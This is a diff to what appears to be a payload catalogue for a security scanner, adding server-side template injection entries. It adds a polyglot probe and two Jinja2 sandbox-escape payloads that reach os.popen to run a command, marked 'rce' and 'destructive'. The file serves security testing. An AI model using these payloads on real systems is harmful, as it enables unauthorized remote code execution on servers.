@@ -55,6 +55,23 @@ entries:
     tags: [ejs, erb, arithmetic]
     risk: read
     expected: "51317"
+  - id: ssti-polyglot-probe
+    payload: "${{<%[%'\"}}%\\."
+    context: template
+    tags: [detection, polyglot]
+    risk: read
+  - id: ssti-jinja-cycler
+    payload: "{{cycler.__init__.__globals__.os.popen('id').read()}}"
+    context: template
+    tags: [jinja2, sandbox, rce, aggressive]
+    risk: destructive
+    expected: "uid="
+  - id: ssti-jinja-lipsum
+    payload: "{{lipsum.__globals__['os'].popen('id').read()}}"
+    context: template
+    tags: [jinja2, sandbox, rce, aggressive]
+    risk: destructive
+    expected: "uid="
   - id: ssti-jinja-rce-marker
     payload: "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}"
     context: template
